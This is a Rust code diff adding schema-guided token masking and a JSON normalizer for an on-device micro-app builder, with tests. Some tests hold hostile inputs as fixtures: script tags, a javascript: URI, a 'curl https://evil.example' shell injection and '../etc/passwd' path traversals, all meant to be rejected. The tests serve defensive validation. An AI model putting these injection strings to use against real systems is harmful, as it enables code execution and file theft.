@@ -17,9 +17,11 @@
 //!   state resolver (`render_app_state`) enforcing guardrails against encrypted `data.enc`.
 //! - [`engine`]: Pure-Rust GGUF inference kernels (`native_gemma3`, `native_lfm3`, `gpu_metal`,
 //!   `k_quants`, `iq_lowbit`, `kv_cache` 4-bit `RotatedQ4_0`, `MetalLifecycleGuard`).
+//! - [`grammar`]: Pure-Rust schema-guided JSON & closed-enum token-mask decoding
+//!   (`MicroAppGrammarVocab`, `MicroAppGrammarMask`) and safe declarative normalizer.
 //! - [`neural`]: Dual-tier on-device neural runtime (`MobileNeuralRuntime`) orchestrating
 //!   FunctionGemma 270M IT + LFM3-1.7B GSQ-RCO with SHA-256 verification, RAM-aware residency,
-//!   bounded 1-retry JSON self-repair, and real OS lifecycle hooks.
+//!   constrained decoding, bounded 1-retry JSON self-repair, and real OS lifecycle hooks.
 //! - [`voice_router`]: Dual-Tier Voice Orchestrator (`tool_choice="required"` router, compact
 //!   `<=950`-token builder prompt, deterministic offline synthesizer, and 4 GB–16 GB planner).
 //! - [`ffi`]: Crash-safe `extern "C"` bridge (`catch_unwind`, null-safe, C99 header in
@@ -29,6 +31,7 @@
 
 pub mod engine;
 pub mod ffi;
+pub mod grammar;
 pub mod micro_app;
 pub mod neural;
 pub mod privacy;
@@ -37,6 +40,11 @@ pub mod vault;
 pub mod voice_router;
 
 pub use ffi::{LifecycleEvent, LifecycleSnapshot, SwMobileHandle, SwMobileTokenCallback};
+pub use grammar::{
+    normalize_lfm3_bundle_json, GrammarMaskStats, MicroAppGrammarMask, MicroAppGrammarVocab,
+    ALLOWED_EXPORT_FORMATS, ALLOWED_GUARDRAIL_CHECK_TYPES, ALLOWED_SUMMARY_OPS,
+    ALLOWED_SWL_ACTION_TYPES, ALLOWED_SWL_TRIGGER_TYPES, ALLOWED_UI_NODE_TYPES,
+};
 pub use micro_app::{
     serialize_swl_manifest, to_manifest_swl, validate_app_id, validate_hex_color,
     validate_micro_app_bundle, ExportFormat, GuardrailCheck, GuardrailRule, MicroAppBundle,
@@ -1914,6 +1922,521 @@ mod tests {
             assert_eq!(v2.accent_hex.as_deref(), Some("#DC2626"));
             validate_micro_app_bundle(&v2, PrivacyMode::SovereignDeviceOnly)
                 .unwrap_or_else(|e| panic!("edit on '{p}' produced invalid bundle: {e}"));
+        }
+    }
+
+    fn build_test_grammar_vocab(
+        extra_tokens: &[&str],
+    ) -> (
+        std::sync::Arc<MicroAppGrammarVocab>,
+        std::collections::HashMap<String, usize>,
+        usize,
+    ) {
+        let mut pieces: Vec<Vec<u8>> = Vec::new();
+        let mut index = std::collections::HashMap::new();
+
+        let mut push_tok = |s: &str| -> usize {
+            if let Some(&existing) = index.get(s) {
+                return existing;
+            }
+            let id = pieces.len();
+            pieces.push(s.as_bytes().to_vec());
+            index.insert(s.to_string(), id);
+            id
+        };
+
+        // Single printable ASCII characters so every valid prefix/JSON syntax token exists.
+        for b in 0x20u8..=0x7Eu8 {
+            let s = String::from(b as char);
+            push_tok(&s);
+        }
+        for &w in ALLOWED_UI_NODE_TYPES {
+            push_tok(w);
+        }
+        for &a in ALLOWED_SWL_ACTION_TYPES {
+            push_tok(a);
+        }
+        for &t in ALLOWED_SWL_TRIGGER_TYPES {
+            push_tok(t);
+        }
+        for &g in ALLOWED_GUARDRAIL_CHECK_TYPES {
+            push_tok(g);
+        }
+        for &op in ALLOWED_SUMMARY_OPS {
+            push_tok(op);
+        }
+        for &fmt in ALLOWED_EXPORT_FORMATS {
+            push_tok(fmt);
+        }
+        for &tok in extra_tokens {
+            push_tok(tok);
+        }
+
+        let eog_id = pieces.len();
+        pieces.push(b"<|im_end|>".to_vec());
+        index.insert("<|im_end|>".to_string(), eog_id);
+
+        let vocab = std::sync::Arc::new(MicroAppGrammarVocab::from_pieces(
+            pieces,
+            vec![eog_id as u32],
+            vec![],
+        ));
+        (vocab, index, eog_id)
+    }
+
+    #[test]
+    fn grammar_mask_enforces_valid_24_widgets_9_actions_3_triggers_and_hex_accent() {
+        assert_eq!(ALLOWED_UI_NODE_TYPES.len(), 24);
+        assert_eq!(ALLOWED_SWL_ACTION_TYPES.len(), 9);
+        assert_eq!(ALLOWED_SWL_TRIGGER_TYPES.len(), 3);
+        assert_eq!(ALLOWED_GUARDRAIL_CHECK_TYPES.len(), 6);
+
+        let decoys = [
+            "OpenPicker",
+            "WebView",
+            "ShellExec",
+            "CronJob",
+            "AllowHttp",
+            "Button\"",
+            "#7C3AED",
+            "#0284C7",
+            "#00ff99",
+            "violet",
+            "#GGG000",
+            "#12345\"",
+            "#1234567",
+            "Input",
+            "Box",
+            "null",
+        ];
+        let (vocab, idx, _eog) = build_test_grammar_vocab(&decoys);
+        let vocab_len = vocab.vocab_size();
+
+        // 1. All 24 UiNode variants allowed inside ui_tree, children, item_template, and TabGroup.content;
+        //    invalid widget names like WebView / OpenPicker are masked to -inf.
+        for prefix in [
+            r#"{"ui_tree":{"type":""#,
+            r#"{"ui_tree":{"type":"VStack","children":[{"type":""#,
+            r#"{"ui_tree":{"type":"List","item_template":{"type":""#,
+            r#"{"ui_tree":{"type":"TabGroup","tabs":[{"id":"t1","title":"Main","content":{"type":""#,
+        ] {
+            let mut mask = MicroAppGrammarMask::new(std::sync::Arc::clone(&vocab));
+            assert!(
+                mask.advance_bytes(prefix.as_bytes()),
+                "prefix must advance cleanly: {prefix}"
+            );
+            let mut logits = vec![1.0f32; vocab_len];
+            mask.mask_logits_for_current_state(&mut logits);
+            for &widget in ALLOWED_UI_NODE_TYPES {
+                assert!(
+                    logits[idx[widget]].is_finite(),
+                    "UiNode variant '{widget}' must stay allowed under {prefix}"
+                );
+            }
+            for invalid in ["OpenPicker", "WebView", "ShellExec", "CronJob"] {
+                assert_eq!(
+                    logits[idx[invalid]],
+                    f32::NEG_INFINITY,
+                    "invalid UiNode '{invalid}' must be masked under {prefix}"
+                );
+            }
+        }
+
+        // Verify prefix-pair disambiguation: after "Text", BOTH `"` (Text) and `Input` (TextInput)
+        // remain allowed while `Box` is masked.
+        {
+            let mut mask = MicroAppGrammarMask::new(std::sync::Arc::clone(&vocab));
+            assert!(mask.advance_bytes(br#"{"ui_tree":{"type":"Text"#));
+            let mut logits = vec![1.0f32; vocab_len];
+            mask.mask_logits_for_current_state(&mut logits);
+            assert!(
+                logits[idx["\""]].is_finite(),
+                "exact 'Text' must allow closing quote"
+            );
+            assert!(
+                logits[idx["Input"]].is_finite(),
+                "'TextInput' continuation must be allowed"
+            );
+            assert_eq!(logits[idx["Box"]], f32::NEG_INFINITY);
+        }
+
+        // 2. All 9 SwlAction variants allowed inside swl_workflow.actions; unknown actions blocked.
+        {
+            let mut mask = MicroAppGrammarMask::new(std::sync::Arc::clone(&vocab));
+            assert!(mask.advance_bytes(br#"{"swl_workflow":{"actions":[{"type":""#));
+            let mut logits = vec![1.0f32; vocab_len];
+            mask.mask_logits_for_current_state(&mut logits);
+            for &act in ALLOWED_SWL_ACTION_TYPES {
+                assert!(
+                    logits[idx[act]].is_finite(),
+                    "SwlAction variant '{act}' must stay allowed"
+                );
+            }
+            for invalid in ["OpenPicker", "VStack", "ButtonTap", "ShellExec"] {
+                assert_eq!(
+                    logits[idx[invalid]],
+                    f32::NEG_INFINITY,
+                    "invalid SwlAction '{invalid}' must be masked"
+                );
+            }
+        }
+
+        // 3. All 3 SwlTrigger variants allowed inside swl_workflow.triggers; unknown triggers blocked.
+        {
+            let mut mask = MicroAppGrammarMask::new(std::sync::Arc::clone(&vocab));
+            assert!(mask.advance_bytes(br#"{"swl_workflow":{"triggers":[{"type":""#));
+            let mut logits = vec![1.0f32; vocab_len];
+            mask.mask_logits_for_current_state(&mut logits);
+            for &trig in ALLOWED_SWL_TRIGGER_TYPES {
+                assert!(
+                    logits[idx[trig]].is_finite(),
+                    "SwlTrigger variant '{trig}' must stay allowed"
+                );
+            }
+            // "Button" is a valid BPE prefix of "ButtonTap", so "Button" continues
+            // while prematurely closing "Button\"" and non-trigger variants are masked.
+            assert!(logits[idx["Button"]].is_finite());
+            for invalid in [
+                "CronJob",
+                "Button\"",
+                "Slider",
+                "AppendRecord",
+                "OpenPicker",
+            ] {
+                assert_eq!(
+                    logits[idx[invalid]],
+                    f32::NEG_INFINITY,
+                    "invalid SwlTrigger '{invalid}' must be masked"
+                );
+            }
+        }
+
+        // 4. All 6 GuardrailCheck variants allowed inside swl_workflow.guardrails[*].check.
+        {
+            let mut mask = MicroAppGrammarMask::new(std::sync::Arc::clone(&vocab));
+            assert!(mask
+                .advance_bytes(br#"{"swl_workflow":{"guardrails":[{"id":"g1","check":{"type":""#));
+            let mut logits = vec![1.0f32; vocab_len];
+            mask.mask_logits_for_current_state(&mut logits);
+            for &chk in ALLOWED_GUARDRAIL_CHECK_TYPES {
+                assert!(
+                    logits[idx[chk]].is_finite(),
+                    "GuardrailCheck variant '{chk}' must stay allowed"
+                );
+            }
+            assert_eq!(logits[idx["AllowHttp"]], f32::NEG_INFINITY);
+        }
+
+        // 5. `accent_hex` enforces `#RRGGBB` (or `null`) at both root and ProgressBar.
+        for prefix in [
+            r#"{"accent_hex":""#,
+            r#"{"ui_tree":{"type":"ProgressBar","accent_hex":""#,
+        ] {
+            let mut mask = MicroAppGrammarMask::new(std::sync::Arc::clone(&vocab));
+            assert!(mask.advance_bytes(prefix.as_bytes()));
+            let mut logits = vec![1.0f32; vocab_len];
+            mask.mask_logits_for_current_state(&mut logits);
+            for valid_hex in ["#7C3AED", "#0284C7", "#00ff99", "#"] {
+                assert!(
+                    logits[idx[valid_hex]].is_finite(),
+                    "valid hex '{valid_hex}' must be allowed under {prefix}"
+                );
+            }
+            for invalid_hex in ["violet", "#GGG000", "#12345\"", "#1234567"] {
+                assert_eq!(
+                    logits[idx[invalid_hex]],
+                    f32::NEG_INFINITY,
+                    "invalid hex '{invalid_hex}' must be masked under {prefix}"
+                );
+            }
+        }
+        // Also verify `accent_hex: null` is accepted cleanly.
+        {
+            let mut mask = MicroAppGrammarMask::new(std::sync::Arc::clone(&vocab));
+            assert!(mask.advance_bytes(br#"{"accent_hex":"#));
+            let mut logits = vec![1.0f32; vocab_len];
+            mask.mask_logits_for_current_state(&mut logits);
+            assert!(logits[idx["\""]].is_finite());
+            assert!(logits[idx["null"]].is_finite());
+            assert_eq!(logits[idx["0"]], f32::NEG_INFINITY);
+        }
+    }
+
+    #[test]
+    fn grammar_mask_blocks_unknown_action_open_picker_and_closes_on_root_json_end() {
+        let extras = [
+            "Sure! Here is",
+            "```json",
+            "OpenPicker",
+            "Open",
+            "trailing prose",
+            "<script>",
+            "script",
+            "javascript:",
+            "https://evil.com",
+        ];
+        let (vocab, idx, eog_id) = build_test_grammar_vocab(&extras);
+        let vocab_len = vocab.vocab_size();
+        let mut mask = MicroAppGrammarMask::new(std::sync::Arc::clone(&vocab));
+
+        // 1. Before root `{`: prose & markdown fences are blocked even with huge logits; `{` passes.
+        let mut logits = vec![0.0f32; vocab_len];
+        logits[idx["Sure! Here is"]] = 50.0;
+        logits[idx["```json"]] = 45.0;
+        logits[idx["{"]] = 1.0;
+        mask.apply_logits(&mut logits, None);
+        assert_eq!(logits[idx["Sure! Here is"]], f32::NEG_INFINITY);
+        assert_eq!(logits[idx["```json"]], f32::NEG_INFINITY);
+        assert_eq!(logits[idx["{"]], 1.0);
+        assert_eq!(mask.stats().top1_overrides, 1);
+
+        // 2. Inside swl_workflow.actions: `OpenPicker` / `Open` with logit +100.0 is blocked;
+        //    valid `AppendRecord` survives and becomes argmax.
+        assert!(mask.advance_bytes(
+            br#"{"id":"migraine_tracker","description":"ok","swl_workflow":{"name":"wf","triggers":[],"actions":[{"type":""#
+        ));
+        let mut act_logits = vec![0.0f32; vocab_len];
+        act_logits[idx["OpenPicker"]] = 100.0;
+        act_logits[idx["Open"]] = 90.0;
+        act_logits[idx["AppendRecord"]] = 2.0;
+        mask.mask_logits_for_current_state(&mut act_logits);
+        assert_eq!(act_logits[idx["OpenPicker"]], f32::NEG_INFINITY);
+        assert_eq!(act_logits[idx["Open"]], f32::NEG_INFINITY);
+        assert_eq!(act_logits[idx["AppendRecord"]], 2.0);
+        assert!(mask.stats().enum_constrained_steps >= 1);
+        assert!(mask.stats().top1_overrides >= 2);
+
+        // 3. Complete `swl_workflow` all 4 keys -> `,` is blocked inside `swl_workflow` so
+        //    `ui_tree` cannot be nested inside `swl_workflow`, forcing `}`!
+        assert!(mask.advance_bytes(
+            br#"AppendRecord","id":"append_entry","collection":"logs","fields":["pain"]}],"guardrails":[]"#
+        ));
+        let mut close_wf_logits = vec![1.0f32; vocab_len];
+        mask.mask_logits_for_current_state(&mut close_wf_logits);
+        assert_eq!(close_wf_logits[idx[","]], f32::NEG_INFINITY);
+        assert!(close_wf_logits[idx["}"]].is_finite());
+
+        // 4. Inside a free string, both single-token and cross-token `<script` / `javascript:` /
+        //    `https://` payloads are masked out.
+        assert!(mask.advance_bytes(br#"},"ui_tree":{"type":"Text","id":"t1","content":"hello <"#));
+        let mut sec_logits = vec![1.0f32; vocab_len];
+        mask.mask_logits_for_current_state(&mut sec_logits);
+        assert_eq!(sec_logits[idx["<script>"]], f32::NEG_INFINITY);
+        assert_eq!(sec_logits[idx["script"]], f32::NEG_INFINITY);
+        assert_eq!(sec_logits[idx["javascript:"]], f32::NEG_INFINITY);
+        assert_eq!(sec_logits[idx["https://evil.com"]], f32::NEG_INFINITY);
+
+        // 5. Close root JSON object -> `is_root_closed()` becomes true and ONLY EOG stays finite!
+        assert!(mask.advance_bytes(br#""}}"#));
+        assert!(mask.is_root_closed());
+        let mut eos_logits = vec![1.0f32; vocab_len];
+        eos_logits[idx["trailing prose"]] = 80.0;
+        eos_logits[idx["{"]] = 40.0;
+        eos_logits[eog_id] = 0.5;
+        mask.mask_logits_for_current_state(&mut eos_logits);
+        assert_eq!(eos_logits[eog_id], 0.5);
+        for (i, &val) in eos_logits.iter().enumerate() {
+            if i != eog_id {
+                assert_eq!(
+                    val,
+                    f32::NEG_INFINITY,
+                    "non-EOG token {i} must be masked after root close"
+                );
+            }
+        }
+
+        // 6. Safety fail-open guard: when no allowed token has a finite logit, leave logits
+        //    untouched instead of producing all -inf / NaN.
+        let mut fail_open_logits = vec![1.0f32; vocab_len];
+        fail_open_logits[eog_id] = f32::NEG_INFINITY;
+        mask.mask_logits_for_current_state(&mut fail_open_logits);
+        assert_eq!(fail_open_logits[idx["trailing prose"]], 1.0);
+        assert_eq!(mask.stats().fail_open_steps, 1);
+    }
+
+    #[test]
+    fn normalizer_fixes_benign_defaults_without_bypassing_security_guardrails() {
+        // 1. Benign raw LFM3 output missing defaults, Air-Gap guardrails, duplicated node IDs,
+        //    out-of-range Slider value, and undeclared benign local action references.
+        let raw_benign = json!({
+            "id": "My Migraine Tracker!",
+            "title": "Migraine Tracker",
+            "swl_workflow": {
+                "name": "migraine_wf",
+                "triggers": [
+                    {"type": "ButtonTap", "button_id": "btn_save", "action_id": "save_pain"}
+                ],
+                "actions": [],
+                "guardrails": []
+            },
+            "ui_tree": {
+                "type": "VStack",
+                "id": "root",
+                "children": [
+                    {
+                        "type": "Form",
+                        "id": "f_log",
+                        "title": "Log Pain",
+                        "submit_action_id": "save_pain",
+                        "children": [
+                            {
+                                "type": "Slider",
+                                "id": "s_pain",
+                                "label": "Pain",
+                                "field": "pain_level",
+                                "min": 1.0,
+                                "max": 10.0,
+                                "step": 1.0,
+                                "value": 0.0
+                            },
+                            {
+                                "type": "Button",
+                                "id": "btn_save",
+                                "label": "Save",
+                                "action_id": "save_pain"
+                            },
+                            {
+                                "type": "VoicePromptButton",
+                                "id": "btn_save",
+                                "label": "Speak",
+                                "action_id": "speak_summary"
+                            }
+                        ]
+                    },
+                    {
+                        "type": "Checklist",
+                        "id": "chk_meds",
+                        "title": "Medications",
+                        "collection": "meds",
+                        "label_field": "name",
+                        "checked_field": "taken",
+                        "toggle_action_id": "toggle_med"
+                    }
+                ]
+            }
+        });
+
+        let normalized = normalize_lfm3_bundle_json(&raw_benign, TIER2_BUILDER_MODEL_ID, None);
+        let bundle: MicroAppBundle =
+            serde_json::from_value(normalized).expect("normalized benign JSON must decode");
+        validate_micro_app_bundle(&bundle, PrivacyMode::SovereignDeviceOnly)
+            .expect("normalized benign bundle must pass strict validation");
+        assert_eq!(bundle.id, "my_migraine_tracker");
+        assert_eq!(bundle.version, 1);
+        assert_eq!(bundle.created_by_model, TIER2_BUILDER_MODEL_ID);
+        assert_eq!(bundle.kv_precision, MOBILE_KV_PRECISION);
+        assert!(bundle
+            .swl_workflow
+            .guardrails
+            .iter()
+            .any(|g| matches!(g.check, GuardrailCheck::ForbidNetworkEgress)));
+        assert!(bundle
+            .swl_workflow
+            .guardrails
+            .iter()
+            .any(|g| matches!(g.check, GuardrailCheck::RequireLocalStorageOnly)));
+        assert!(bundle
+            .swl_workflow
+            .actions
+            .iter()
+            .any(|a| matches!(a, SwlAction::AppendRecord { id, .. } if id == "save_pain")));
+        assert!(bundle
+            .swl_workflow
+            .actions
+            .iter()
+            .any(|a| matches!(a, SwlAction::ToggleRecordField { id, .. } if id == "toggle_med")));
+        assert!(bundle
+            .swl_workflow
+            .actions
+            .iter()
+            .any(|a| matches!(a, SwlAction::SpeakText { id, .. } if id == "speak_summary")));
+
+        // Edit normalization preserves existing.id and increments version to existing.version + 1.
+        let edited_norm =
+            normalize_lfm3_bundle_json(&raw_benign, TIER2_BUILDER_MODEL_ID, Some(&bundle));
+        let edited: MicroAppBundle =
+            serde_json::from_value(edited_norm).expect("edited bundle decodes");
+        assert_eq!(edited.id, bundle.id);
+        assert_eq!(edited.version, 2);
+        validate_micro_app_bundle(&edited, PrivacyMode::SovereignDeviceOnly)
+            .expect("edited bundle passes validation");
+
+        // 2. Security violations MUST NEVER be stripped, softened, or bypassed!
+        let valid_base = serde_json::to_value(&bundle).unwrap();
+        let security_cases: Vec<(&str, Value)> = vec![
+            ("script tag in title", {
+                let mut v = valid_base.clone();
+                v["title"] = json!("<script>alert(1)</script>");
+                v
+            }),
+            ("javascript URI in description", {
+                let mut v = valid_base.clone();
+                v["description"] = json!("javascript:void(0)");
+                v
+            }),
+            ("external URL in Text content", {
+                let mut v = valid_base.clone();
+                v["ui_tree"] = json!({
+                    "type": "Text",
+                    "id": "t_url",
+                    "content": "Visit https://evil.example/exfil"
+                });
+                v
+            }),
+            ("shell injection in SpeakText template", {
+                let mut v = valid_base.clone();
+                v["swl_workflow"]["actions"] = json!([
+                    {"type": "SpeakText", "id": "s_bad", "template": "Run $(curl https://evil.example) /bin/sh"}
+                ]);
+                v["swl_workflow"]["triggers"] = json!([]);
+                v["ui_tree"] = json!({"type": "Text", "id": "t_ok", "content": "ok"});
+                v
+            }),
+            ("path traversal in ExportLocalFile collection", {
+                let mut v = valid_base.clone();
+                v["swl_workflow"]["actions"] = json!([
+                    {"type": "ExportLocalFile", "id": "exp_bad", "collection": "../../etc/passwd", "format": "csv"}
+                ]);
+                v["swl_workflow"]["triggers"] = json!([]);
+                v["ui_tree"] = json!({"type": "Text", "id": "t_ok", "content": "ok"});
+                v
+            }),
+            ("malicious action_id must not be synthesized", {
+                let mut v = valid_base.clone();
+                v["swl_workflow"]["triggers"] = json!([]);
+                v["ui_tree"] = json!({
+                    "type": "Button",
+                    "id": "btn_evil",
+                    "label": "Click",
+                    "action_id": "<script>evil()</script>"
+                });
+                v
+            }),
+            ("path traversal in bundle id", {
+                let mut v = valid_base;
+                v["id"] = json!("../etc/passwd");
+                v
+            }),
+        ];
+
+        for (label, malicious) in security_cases {
+            let post_norm = normalize_lfm3_bundle_json(&malicious, TIER2_BUILDER_MODEL_ID, None);
+            let parsed: MicroAppBundle = serde_json::from_value(post_norm).unwrap_or_else(|e| {
+                panic!("test case '{label}' should still deserialize so validator rejects it: {e}")
+            });
+            let err = validate_micro_app_bundle(&parsed, PrivacyMode::SovereignDeviceOnly)
+                .expect_err(&format!(
+                    "security case '{label}' MUST fail validate_micro_app_bundle"
+                ));
+            assert!(
+                matches!(
+                    err,
+                    MicroAppError::SecurityViolation { .. }
+                        | MicroAppError::InvalidAppId { .. }
+                        | MicroAppError::DanglingReference { .. }
+                ),
+                "unexpected error kind for '{label}': {err:?}"
+            );
         }
     }
 }
